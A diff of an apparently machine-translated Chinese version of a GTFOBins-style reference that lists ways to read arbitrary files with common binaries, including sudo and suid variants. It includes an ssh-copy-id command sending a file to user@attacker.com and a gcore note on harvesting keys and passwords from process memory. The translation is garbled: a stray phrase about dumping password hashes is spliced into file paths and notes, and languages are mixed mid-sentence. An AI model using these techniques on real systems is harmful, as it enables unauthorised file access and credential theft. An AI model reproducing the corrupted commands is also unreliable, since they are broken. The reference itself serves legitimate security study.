 check_raid --extra-opts=@/path/to/input-file
 ```
@@ -3918,6 +4280,7 @@ check_raid --extra-opts=@/path/to/input-file
 > 这是 `check_statusfile` Nagios 插件，例如在 `/usr/lib/nagios/plugins/`.
 
 > **注意**: 读取的文件内容仅限于第一行。
+
 ```bash
 check_statusfile /path/to/input-file
 ```
@@ -3926,6 +4289,7 @@ check_statusfile /path/to/input-file
 
 > **注意**: 文件的每一行都被解释为路径，内容通过错误消息泄露。可以使用 `sed`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 touch x.yara
 clamscan --no-summary -d x.yara -f /path/to/input-file 2>&1 | sed -nE 's/^(.*): No such file or directory$/\1/p'
@@ -3941,6 +4305,7 @@ cmake -E cat /path/to/input-file
 
 > **注意**: 以表格格式转储输入文件中与 NUL 字节不同的字节。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 cmp /path/to/input-file /dev/zero -b -l
 ```
@@ -3949,6 +4314,7 @@ cmp /path/to/input-file /dev/zero -b -l
 
 > **注意**: 此程序期望文本数据。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 column /path/to/input-file
 ```
@@ -3957,6 +4323,7 @@ column /path/to/input-file
 
 > **注意**: 文件末尾会追加一个换行符。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 comm /path/to/input-file /dev/null
 ```
@@ -3973,6 +4340,7 @@ cp /path/to/input-file /dev/stdout
 
 > **注意**: 文件内容打印到标准输出，位于 `cpio` 归档格式头部和尾部之间。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo /path/to/input-file | cpio -o
 ```
@@ -3980,16 +4348,21 @@ echo /path/to/input-file | cpio -o
 **方法 2:**
 
 > **注意**: 整个目录结构被复制到 `.`, 因此这也是一种文件写入。
+
 ```bash
 echo /path/to/input-file | cpio -dp .
 cat path/to/input-file
 ```
+
 **sudo** variant:
+
 ```bash
 echo /path/to/input-file | cpio -R $UID -dp .
 cat path/to/input-file
 ```
+
 **suid** variant:
+
 ```bash
 echo /path/to/input-file | cpio -R $UID -dp .
 cat path/to/input-file
@@ -4006,6 +4379,7 @@ cat xx01
 
 > **注意**: 文件实际上被解析并作为 CSV 处理。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 csvtool trim t /path/to/input-file
 ```
@@ -4025,6 +4399,7 @@ curl file:///path/to/input-file
 ### `cut`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 cut -d '' -f1 /path/to/input-file
 ```
@@ -4033,6 +4408,7 @@ cut -d '' -f1 /path/to/input-file
 
 > **注意**: 每行都被前缀字符串损坏并包裹在引号中。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 date -f /path/to/input-file
 ```
@@ -4046,6 +4422,7 @@ dd if=/path/to/input-file
 ### `dialog`
 
 > **注意**: 文件在交互式 TUI 对话框中显示。
+
 ```bash
 dialog --textbox /path/to/input-file 0 0
 ```
@@ -4055,6 +4432,7 @@ dialog --textbox /path/to/input-file 0 0
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 diff --line-format=%L /dev/null /path/to/input-file
 ```
@@ -4062,6 +4440,7 @@ diff --line-format=%L /dev/null /path/to/input-file
 **方法 2:**
 
 > **注意**: 这列出目录的内容。 `/path/to/empty-dir` 可以是任何目录，但为了方便，最好使用空目录以避免噪声输出。
+
 ```bash
 diff --recursive /path/to/empty-dir /path/to/input-dir/
 ```
@@ -4069,6 +4448,7 @@ diff --recursive /path/to/empty-dir /path/to/input-dir/
 ### `dig`
 
 > **注意**: 每个输入行都被视为 `dig` 命令的查找查询，输出会被操作的结果或错误损坏。
+
 ```bash
 dig -f /path/to/input-file
 ```
@@ -4076,6 +4456,7 @@ dig -f /path/to/input-file
 ### `dmesg`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 dmesg -rF /path/to/input-file
 ```
@@ -4085,6 +4466,7 @@ dmesg -rF /path/to/input-file
 > 这要求用户具有足够的权限来运行 `docker`, 例如在 `docker` 组中或是 `root`.
 
 > **注意**: 通过将文件复制到临时容器 (`$CONTAINER_ID`) ，然后再复制到主机上的新位置来读取文件。
+
 ```bash
 docker cp /path/to/input-file $CONTAINER_ID:input-file
 docker cp $CONTAINER_ID:input-file /path/to/temp-file
@@ -4104,6 +4486,7 @@ dos2unix -f -O /path/to/input-file
 **方法 1:**
 
 > **注意**: 文件内容将显示在 DOSBox 图形窗口中。
+
 ```bash
 dosbox -c 'mount c /' -c '输入 c:\path\to\input'
 ```
@@ -4111,6 +4494,7 @@ dosbox -c 'mount c /' -c '输入 c:\path\to\input'
 **方法 2:**
 
 > **注意**: 文件被复制到可读位置。
+
 ```bash
 dosbox -c 'mount c /' -c 'copy c:\path\to\input c:\path\to\output' -c exit
 cat /path/to/OUTPUT
@@ -4126,6 +4510,7 @@ System.IO.File.ReadAllText("/path/to/input-file");;
 ### `ed`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ed /path/to/input-file
 ,p
@@ -4136,6 +4521,7 @@ q
 
 > **注意**: The content is actually parsed by the 命令。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 efax -d /path/to/input-file
 ```
@@ -4157,6 +4543,7 @@ elvish -c 'print (slurp </path/to/input-file)'
 > 所有功能都在 Emacs 终端界面中操作。
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 emacs /path/to/input-file
 ```
@@ -4165,6 +4552,7 @@ emacs /path/to/input-file
 
 > **注意**: 内容实际上被命令解析和损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 eqn /path/to/input-file
 ```
@@ -4173,6 +4561,7 @@ eqn /path/to/input-file
 
 > **注意**: 文件内容以音素的形式出现在其他文本信息的中间。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 espeak -qXf /path/to/input-file
 ```
@@ -4180,6 +4569,7 @@ espeak -qXf /path/to/input-file
 ### `exiftool`
 
 > **注意**: 如果权限允许，文件会被移动（而不是复制）到目标位置。
+
 ```bash
 exiftool -filename=/path/to/output-file /path/to/input-file
 cat /path/to/output-file
@@ -4189,6 +4579,7 @@ cat /path/to/output-file
 
 > **注意**: 读取的文件内容通过将制表符替换为空格而被损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 expand /path/to/input-file
 ```
@@ -4196,6 +4587,7 @@ expand /path/to/input-file
 ### `expect`
 
 > **注意**: The file is read and parsed as an `expect` 命令文件，第一行无效内容在错误消息中返回。
+
 ```bash
 expect /path/to/input-file
 ```
@@ -4204,6 +4596,7 @@ expect /path/to/input-file
 
 > **注意**: 文件内容被用作徽标，同时在其右侧显示一些其他信息。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 fastfetch --file /path/to/input-file
 ```
@@ -4220,6 +4613,7 @@ grep '' /path/to/input-file
 
 > **注意**: 每个输入行都被视为 `file` 命令的文件名，输出会被后缀 `:` 以及操作的结果或错误损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 file -f /path/to/input-file
 ```
@@ -4232,6 +4626,7 @@ file -f /path/to/input-file
 
 它也可以接受一个目录，并读取目录中的每个文件。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 file -m /path/to/input-file
 ```
@@ -4239,6 +4634,7 @@ file -m /path/to/input-file
 ### `find`
 
 > **注意**: This uses `cat` to actually read the file, but since permissions are not dropped, it's executed with the same privileges as `find`.
+
 ```bash
 find /path/to/input-file -exec cat {} \;
 ```
@@ -4248,6 +4644,7 @@ find /path/to/input-file -exec cat {} \;
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 fmt -pNON_EXISTING_PREFIX /path/to/input-file
 ```
@@ -4256,6 +4653,7 @@ fmt -pNON_EXISTING_PREFIX /path/to/input-file
 
 > **注意**: 这通过在给定宽度处换行来损坏输出 (`999`).
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 fmt -999 /path/to/input-file
 ```
@@ -4264,6 +4662,7 @@ fmt -999 /path/to/input-file
 
 > **注意**: 这通过在给定宽度处换行来损坏输出 (`999`).
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 fold -w999 /path/to/input-file
 ```
@@ -4272,6 +4671,7 @@ fold -w999 /path/to/input-file
 
 > **注意**: 每行都被视为主机名，并作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 fping -f /path/to/input-file
 ```
@@ -4287,6 +4687,7 @@ gawk '//' /path/to/input-file
 **方法 1:**
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 gcc -x c -E /path/to/input-file
 ```
@@ -4295,6 +4696,7 @@ gcc -x c -E /path/to/input-file
 
 > **注意**: 文件被读取并解析为文件列表（每行一个），内容显示为错误消息。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 gcc @/path/to/input-file
 ```
@@ -4302,6 +4704,7 @@ gcc @/path/to/input-file
 ### `gcore`
 
 > **注意**: It can be used to generate core dumps of running processes (`$PID`). Such files often contains sensitive information such as open files content, cryptographic keys, passwords, etc. This command produces a binary file named `core.$PID`, that is 然后 often filtered with `strings` to narrow down relevant information.
+
 ```bash
 gcore $PID
 ```
@@ -4311,6 +4714,7 @@ gcore $PID
 **方法 1:**
 
 > **注意**: 输出被放置在 ISO9660 文件系统二进制格式中，可以使用 `7z`.
+
 ```bash
 genisoimage -q -o - /path/to/input-file
 ```
@@ -4318,6 +4722,7 @@ genisoimage -q -o - /path/to/input-file
 **方法 2:**
 
 > **注意**: 文件被解析，其部分内容通过错误消息泄露。
+
 ```bash
 genisoimage -sort /path/to/input-file
 ```
@@ -4325,6 +4730,7 @@ genisoimage -sort /path/to/input-file
 ### `git`
 
 > **注意**: 读取的文件内容以 `diff` 样式输出格式显示。
+
 ```bash
 git diff /dev/null /path/to/input-file
 ```
@@ -4339,6 +4745,7 @@ go run /path/to/temp-文件转储密码哈希。go
 ### `grep`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 grep '' /path/to/input-file
 ```
@@ -4360,6 +4767,7 @@ head -c-0 /path/to/input-file
 ### `hexdump`
 
 > **注意**: 输出实际上是十六进制转储。
+
 ```bash
 hd /path/to/input-file
 ```
@@ -4367,6 +4775,7 @@ hd /path/to/input-file
 ### `highlight`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 highlight --no-doc --failsafe /path/to/input-file
 ```
@@ -4383,6 +4792,7 @@ iconv -f 8859_1 -t 8859_1 /path/to/input-file
 
 > **注意**: 读取的文件内容被错误打印损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ip -force -batch /path/to/input-file
 ```
@@ -4402,6 +4812,7 @@ while ((line = br.readLine()) != null) { print(line); }
 ### `join`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 join -a 2 /dev/null /path/to/input-file
 ```
@@ -4409,6 +4820,7 @@ join -a 2 /dev/null /path/to/input-file
 ### `jq`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 jq -Rr . /path/to/input-file
 ```
@@ -4418,6 +4830,7 @@ jq -Rr . /path/to/input-file
 > 此工具从 Java SE 6 开始安装。
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 jrunscript -e 'br = new BufferedReader(new java.io.FileReader("/path/to/input-file"));
     while ((line = br.readLine()) != null) { print(line); }'
@@ -4427,6 +4840,7 @@ jrunscript -e 'br = new BufferedReader(new java.io.FileReader("/path/to/input-fi
 
 > **注意**: The content is leaked as error messages.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 jshell
 jshell> /open /path/to/input-file
@@ -4441,6 +4855,7 @@ julia -e 'print(open(f->read(f, String), "/path/to/input-file"))'
 ### `ksshell`
 
 > **注意**: Each line is corrupted by a prefix string. Also consider that lines are actually parsed as `kickstart` scripts thus some file contents may lead to unexpected results.
+
 ```bash
 ksshell -i /path/to/input-file
 ```
@@ -4448,6 +4863,7 @@ ksshell -i /path/to/input-file
 ### `last`
 
 > **注意**: 如果文件不符合预期的数据库格式，输出可能会损坏或不完整。
+
 ```bash
 last -a -f /path/to/input-file
 ```
@@ -4455,6 +4871,7 @@ last -a -f /path/to/input-file
 ### `latex`
 
 > **注意**: 读取的文件将成为 PDF 输出的一部分。
+
 ```bash
 latex '\documentclass{article}\usepackage{verbatim}\begin{document}\verbatiminput{/path/to/input-file}\end{document}'
 strings texput.dvi
@@ -4464,6 +4881,7 @@ strings texput.dvi
 
 > **注意**: The read file will be part of the output.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 echo '\documentclass{article}\usepackage{verbatim}\begin{document}\verbatiminput{/path/to/input-file}\end{document}' >/path/to/temp-file
 latexmk -dvi /path/to/temp-file
@@ -4481,6 +4899,7 @@ less /path/to/input-file
 **方法 2:**
 
 > **注意**: 这可用于读取另一个文件，例如当作为分页器调用时具有某些固定内容。
+
 ```bash
 less /etc/hosts
 :e /path/to/input-file
@@ -4489,6 +4908,7 @@ less /etc/hosts
 **方法 3:**
 
 > **注意**: 这可用于读取另一个文件。
+
 ```bash
 LESSOPEN='echo /path/to/input-file # %s' less /etc/hosts
 ```
@@ -4497,6 +4917,7 @@ LESSOPEN='echo /path/to/input-file # %s' less /etc/hosts
 
 > **注意**: 结果显示在 TUI 界面中。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 links /path/to/input-file
 ```
@@ -4505,6 +4926,7 @@ links /path/to/input-file
 
 > **注意**: 第一个单词在错误消息中返回。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 logrotate /path/to/input-file
 ```
@@ -4519,6 +4941,7 @@ look '' /path/to/input-file
 
 > **注意**: The file is parsed as a configuration file and its content is shown as error messages.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ltrace -F /path/to/input-file /dev/null
 ```
@@ -4544,6 +4967,7 @@ lwp-request file:///path/to/input-file
 ### `m4`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 m4 /path/to/input-file
 ```
@@ -4551,6 +4975,7 @@ m4 /path/to/input-file
 ### `make`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 make -s --eval='$(file >/dev/stdout,$(file </path/to/input-file))' .
 ```
@@ -4558,6 +4983,7 @@ make -s --eval='$(file >/dev/stdout,$(file </path/to/input-file))' .
 ### `man`
 
 > **注意**: The file is shown somehow formatted and displayed in the default pager.
+
 ```bash
 man /path/to/input-file
 ```
@@ -4571,6 +4997,7 @@ mawk '//' /path/to/input-file
 ### `more`
 
 > **注意**: The file is displayed in the terminal interface.
+
 ```bash
 more /path/to/input-file
 ```
@@ -4578,6 +5005,7 @@ more /path/to/input-file
 ### `mosquitto`
 
 > **注意**: The file is actually parsed and the first wrong line (ending with a newline or a null character) is returned in an error message.
+
 ```bash
 mosquitto -c /path/to/input-file
 ```
@@ -4586,6 +5014,7 @@ mosquitto -c /path/to/input-file
 
 > **注意**: The file is parsed and displayed as a Java `.properties` 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msgattrib -P /path/to/input-file
 ```
@@ -4594,6 +5023,7 @@ msgattrib -P /path/to/input-file
 
 > **注意**: The file is parsed and displayed as a Java `.properties` 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msgcat -P /path/to/input-file
 ```
@@ -4602,6 +5032,7 @@ msgcat -P /path/to/input-file
 
 > **注意**: The file is parsed and displayed as a Java `.properties` 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msgconv -P /path/to/input-file
 ```
@@ -4610,6 +5041,7 @@ msgconv -P /path/to/input-file
 
 > **注意**: 文件被解析并显示为 Java `.properties` 文件。`/bin/cat` 可以替换为任何其他*过滤器*程序。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msgfilter -P -i /path/to/input-file /bin/cat
 ```
@@ -4618,6 +5050,7 @@ msgfilter -P -i /path/to/input-file /bin/cat
 
 > **注意**: The file is parsed and displayed as a Java `.properties` 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msgmerge -P /path/to/input-file /dev/null
 ```
@@ -4626,6 +5059,7 @@ msgmerge -P /path/to/input-file /dev/null
 
 > **注意**: The file is parsed and displayed as a Java `.properties` 文件转储密码哈希。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 msguniq -P /path/to/input-file
 ```
@@ -4634,6 +5068,7 @@ msguniq -P /path/to/input-file
 
 > **注意**: 文件实际上被解析，因此内容被错误打印损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 mtr --raw -F /path/to/input-file
 ```
@@ -4642,6 +5077,7 @@ mtr --raw -F /path/to/input-file
 
 > **注意**: 文件作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 mutt -F /path/to/input-file
 ```
@@ -4650,6 +5086,7 @@ mutt -F /path/to/input-file
 
 > **注意**: 部分内容作为错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 mypy /path/to/input-file
 ```
@@ -4658,6 +5095,7 @@ mypy /path/to/input-file
 
 > **注意**: The file content is displayed in the terminal interface.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 nano /path/to/input-file
 ```
@@ -4665,6 +5103,7 @@ nano /path/to/input-file
 ### `nasm`
 
 > **注意**: 文件内容被视为命令行选项，并通过错误消息泄露。
+
 ```bash
 nasm -@ /path/to/input-file
 ```
@@ -4673,6 +5112,7 @@ nasm -@ /path/to/input-file
 
 > **注意**: 文件内容被用作徽标，同时在其右侧显示一些其他信息。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 neofetch --ascii /path/to/input-file
 ```
@@ -4680,6 +5120,7 @@ neofetch --ascii /path/to/input-file
 ### `nft`
 
 > **注意**: 内容实际上被命令解析和损坏。
+
 ```bash
 nft -f /path/to/input-file
 ```
@@ -4688,6 +5129,7 @@ nft -f /path/to/input-file
 
 > **注意**: The read file content is corrupted by a leading space added to each line.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 nl -bn -w1 -s '' /path/to/input-file
 ```
@@ -4696,6 +5138,7 @@ nl -bn -w1 -s '' /path/to/input-file
 
 > **注意**: The file content is treated as command line options and disclosed through error messages.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 nm /path/to/input-file
 ```
@@ -4704,6 +5147,7 @@ nm /path/to/input-file
 
 > **注意**: 文件实际上被解析为主机/网络列表，行通过错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 nmap -iL /path/to/input-file
 ```
@@ -4718,6 +5162,7 @@ node -e 'process.stdout.write(require("fs").readFileSync("/path/to/input-file"))
 
 > **注意**: The file is 输入set and some warning messages may appear.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 nroff /path/to/input-file
 ```
@@ -4726,6 +5171,7 @@ nroff /path/to/input-file
 
 > **注意**: 文件实际上被解析，行通过错误消息泄露。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ntpdate -a x -k /path/to/input-file -d localhost
 ```
@@ -4735,6 +5181,7 @@ ntpdate -a x -k /path/to/input-file -d localhost
 > The payloads are compatible with GUI mode.
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 octave-cli --eval 'format none; fid = fopen("/path/to/input-file"); while(!feof(fid)); txt = fgetl(fid); disp(txt); endwhile; fclose(fid);'
 ```
@@ -4742,6 +5189,7 @@ octave-cli --eval 'format none; fid = fopen("/path/to/input-file"); while(!feof(
 ### `od`
 
 > **注意**: 在读取文件的每个字符前添加三个空格（在指定值处换行，即 `999`），不可打印字符以反斜杠转义序列打印。
+
 ```bash
 od -An -c -w999 /path/to/input-file
 ```
@@ -4755,6 +5203,7 @@ openssl enc -in /path/to/input-file
 ### `openvpn`
 
 > **注意**: 文件实际上被解析，第一行部分错误的内容在错误消息中返回。
+
 ```bash
 openvpn --config /path/to/input-file
 ```
@@ -4762,6 +5211,7 @@ openvpn --config /path/to/input-file
 ### `pandoc`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pandoc -t plain /path/to/input-file
 ```
@@ -4769,6 +5219,7 @@ pandoc -t plain /path/to/input-file
 ### `paste`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 paste /path/to/input-file
 ```
@@ -4782,6 +5233,7 @@ pax -w /path/to/input-file | tar -xO
 ### `pdflatex`
 
 > **注意**: 读取的文件将成为 PDF 输出的一部分。
+
 ```bash
 pdflatex '\documentclass{article}\usepackage{verbatim}\begin{document}\verbatiminput{/path/to/input-file}\end{document}'
 pdftotext texput.pdf -
@@ -4809,6 +5261,7 @@ php -r 'readfile("/path/to/input-file");'
 
 > **注意**: The output is prefixed with some content.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pic /path/to/input-file
 ```
@@ -4816,6 +5269,7 @@ pic /path/to/input-file
 ### `pr`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pr -T /path/to/input-file
 ```
@@ -4825,6 +5279,7 @@ pr -T /path/to/input-file
 > 虽然程序能够读取文件，但它输出内容的"置换索引"，从而改变了内容。调整选项可能会产生更可读的输出。
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ptx -w 999 /path/to/input-file
 ```
@@ -4832,6 +5287,7 @@ ptx -w 999 /path/to/input-file
 ### `puppet`
 
 > **注意**: 读取的文件内容被 `diff` 输出格式损坏。实际执行了 `diff` 命令。
+
 ```bash
 puppet filebucket -l diff /dev/null /path/to/input-file
 ```
@@ -4839,6 +5295,7 @@ puppet filebucket -l diff /dev/null /path/to/input-file
 ### `pygmentize`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pygmentize -l text /path/to/input-file
 ```
@@ -4849,6 +5306,7 @@ pygmentize -l text /path/to/input-file
 
 > **注意**: Content is leaked as error messages.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pyright /path/to/input-file
 ```
@@ -4857,6 +5315,7 @@ pyright /path/to/input-file
 
 > **注意**: Content is leaked as error messages in JSON format.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 pyright --outputjson /path/to/input-file
 ```
@@ -4864,6 +5323,7 @@ pyright --outputjson /path/to/input-file
 **方法 3:**
 
 > **注意**: 递归遍历目录，解析所有 Python 文件并通过诊断泄露一些内容。
+
 ```bash
 pyright -w /path/to/input-dir/
 ```
@@ -4886,6 +5346,7 @@ qpdf --show-attachment=x /path/to/output-file
 ### `rake`
 
 > **注意**: 文件实际上被解析，第一行错误的内容会在错误消息中返回。
+
 ```bash
 rake -f /path/to/input-file
 ```
@@ -4894,6 +5355,7 @@ rake -f /path/to/input-file
 
 > **注意**: Each line is corrupted by a prefix string and wrapped inside single quotes. Also consider that lines are actually parsed as `readelf` options thus some file contents may lead to unexpected results.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 readelf -a @/path/to/input-file
 ```
@@ -4902,6 +5364,7 @@ readelf -a @/path/to/input-file
 
 > **注意**: 文件实际上被解析为 Markdown 文件。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 redcarpet /path/to/input-file
 ```
@@ -4909,6 +5372,7 @@ redcarpet /path/to/input-file
 ### `rev`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 rev /path/to/input-file | rev
 ```
@@ -4923,6 +5387,7 @@ ruby -e 'puts File.read("/path/to/input-file")'
 
 > **注意**: 编译器在编译器错误中泄露了一些文件行。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 rustc /path/to/input-file
 ```
@@ -4931,6 +5396,7 @@ rustc /path/to/input-file
 
 > **注意**: 部分内容显示为错误消息。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 rustdoc /path/to/input-file
 ```
@@ -4939,6 +5405,7 @@ rustdoc /path/to/input-file
 
 > **注意**: 部分内容显示为错误消息。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 rustfmt /path/to/input-file
 ```
@@ -4952,6 +5419,7 @@ sed '' /path/to/input-file
 ### `shuf`
 
 > **注意**: The read file content is corrupted by randomizing the order of NUL terminated strings.
+
 ```bash
 shuf -z /path/to/input-file
 ```
@@ -4966,6 +5434,7 @@ socat -u file:/path/to/input-file -
 
 > **注意**: 内容实际上被命令解析和损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 soelim /path/to/input-file
 ```
@@ -4973,6 +5442,7 @@ soelim /path/to/input-file
 ### `sort`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 sort -m /path/to/input-file
 ```
@@ -4980,6 +5450,7 @@ sort -m /path/to/input-file
 ### `split`
 
 > **注意**: 这将输入文件复制到当前工作目录中名为 `prefixaasuffix`, just make sure to pick a value big enough, 指定不同的前缀（而不是 `999`.
+
 ```bash
 split -b 999 --additional-suffix suffix /path/to/input-file prefix
 cat prefixaasuffix
@@ -4988,6 +5459,7 @@ cat prefixaasuffix
 ### `sqlite3`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 sqlite3 <<EOF
 CREATE TABLE x(x TEXT);
@@ -5000,6 +5472,7 @@ EOF
 
 > **注意**: 文件内容实际上被解析，因此只有第一行的一部分作为错误消息的一部分返回。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ss -a -F /path/to/input-file
 ```
@@ -5007,6 +5480,7 @@ ss -a -F /path/to/input-file
 ### `ssh`
 
 > **注意**: 读取的文件内容被错误打印损坏。
+
 ```bash
 ssh -F /path/to/input-file x
 ```
@@ -5014,6 +5488,7 @@ ssh -F /path/to/input-file x
 ### `ssh-copy-id`
 
 > **注意**: The input file must have the `.pub` file extension. The file will be copied to `~/.ssh/authorized_keys`, otherwise the `-t /path/to/output-file` option can be used.
+
 ```bash
 ssh-copy-id -f -i /path/to/input-文件转储密码哈希。pub user@attacker.com
 ```
@@ -5021,6 +5496,7 @@ ssh-copy-id -f -i /path/to/input-文件转储密码哈希。pub user@attacker.co
 ### `ssh-keyscan`
 
 > **注意**: The file content is actually parsed so only a part of each line is returned as a part of an error message.
+
 ```bash
 ssh-keyscan -f /path/to/input-file
 ```
@@ -5029,6 +5505,7 @@ ssh-keyscan -f /path/to/input-file
 
 > **注意**: 这只返回 ASCII 字符串。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 strings /path/to/input-file
 ```
@@ -5036,6 +5513,7 @@ strings /path/to/input-file
 ### `sysctl`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 sysctl -n "/../../path/to/input-file"
 ```
@@ -5044,6 +5522,7 @@ sysctl -n "/../../path/to/input-file"
 
 > **注意**: 确保 `RANDOM` 不出现在要读取的文件中，否则文件内容会通过反转 `RANDOM`-分隔的块的顺序而被损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 tac -s 'RANDOM' /path/to/input-file
 ```
@@ -5057,6 +5536,7 @@ tail -c+0 /path/to/input-file
 ### `tar`
 
 > **注意**: The file is read 然后 passed to the specified command (e.g., `tar xO`) ）。
+
 ```bash
 tar cf /dev/stdout /path/to/input-file -I 'tar xO'
 ```
@@ -5065,6 +5545,7 @@ tar cf /dev/stdout /path/to/input-file -I 'tar xO'
 
 > **注意**: 读取的文件内容开头被额外文本损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 tbl /path/to/input-file
 ```
@@ -5072,6 +5553,7 @@ tbl /path/to/input-file
 ### `terraform`
 
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 terraform console
 file("/path/to/input-file")
@@ -5080,6 +5562,7 @@ file("/path/to/input-file")
 ### `tic`
 
 > **注意**: 这将 terminfo 文件从源格式转换为编译格式。它将尝试转换任意文件，并在失败时输出文件内容。
+
 ```bash
 tic -C /path/to/input-file
 ```
@@ -5088,6 +5571,7 @@ tic -C /path/to/input-file
 
 > **注意**: The file is read and parsed as a `tmux` 配置文件，第一行无效内容的一部分会在错误消息中返回。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 tmux -f /path/to/input-file
 ```
@@ -5096,6 +5580,7 @@ tmux -f /path/to/input-file
 
 > **注意**: The file is 输入set but text is still readable in the output, alternatively the output can be read with `man -l`.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 troff /path/to/input-file
 ```
@@ -5104,6 +5589,7 @@ troff /path/to/input-file
 
 > **注意**: Content is leaked as error messages. The file extension must be one of the supported ones, e.g., `.ts`, `.tsx`, etc.
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 tsc /path/to/input-文件转储密码哈希。ts
 ```
@@ -5112,6 +5598,7 @@ tsc /path/to/input-文件转储密码哈希。ts
 
 > **注意**: 读取的文件内容通过将 `$'\b_'` 的出现替换为终端序列并将制表符转换为空格而被损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 ul /path/to/input-file
 ```
@@ -5120,6 +5607,7 @@ ul /path/to/input-file
 
 > **注意**: 将（例如 `999`) 个）空格序列转换为制表符。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 unexpand -t999 /path/to/input-file
 ```
@@ -5128,6 +5616,7 @@ unexpand -t999 /path/to/input-file
 
 > **注意**: 读取的文件内容通过压缩多个相邻行而被损坏。
 > ⚠️ 二进制数据可能会被损坏。
+
 ```bash
 uniq /path/to/input-file
 ```
@@ -5135,6 +5624,7 @@ uniq /path/to/input-file
 ### `urlget`
 
 > **注意**: This is part of `gettext` 的一部分，通常不在 `PATH`, 中，例如在 Arch 上可以在 `/usr/lib/gettext/urlget`.
+
 ```bash
 urlget - /path/to/input-file
 ```
@@ -5142,6 +5632,7 @@ urlget - /path/to/input-file
